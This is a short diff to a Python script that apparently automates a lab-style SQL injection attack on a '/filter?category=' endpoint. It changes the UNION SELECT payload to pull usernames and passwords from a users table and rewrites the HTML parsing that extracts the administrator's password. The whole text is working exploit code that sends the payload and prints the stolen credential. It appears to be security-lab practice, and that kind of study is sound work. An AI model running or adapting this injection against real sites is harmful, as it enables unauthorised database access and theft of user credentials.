@@ -16,14 +16,14 @@ def get_csrf_token(s,url):
 	return csrf
 
 def sqli_union_retrieve_data(s,url):
-	path="/filter?category=Lifestyle"
-	payload="' union select NULL, username || '*' || password from users-- -"
+	path="/filter?category=Pets"
+	payload="' union select username,password from users-- -"
 	payload_enc=urllib.parse.quote(payload)
 	print(payload_enc)
 	r=s.get(url+path+payload_enc,verify=False,proxies=proxies)
 	print(r.text)
 	soup=BeautifulSoup(r.text,'html.parser')
-	password=soup.find(string=re.compile(r".*administrator.*")).split('*')[1]
+	password=soup.find(string=re.compile(r".*administrator.*")).parent.find_next('td').contents[0]
 	if password:
 		print(f"[+] Congratulations Sqli payload was successful and the password is {password}")
 		return password
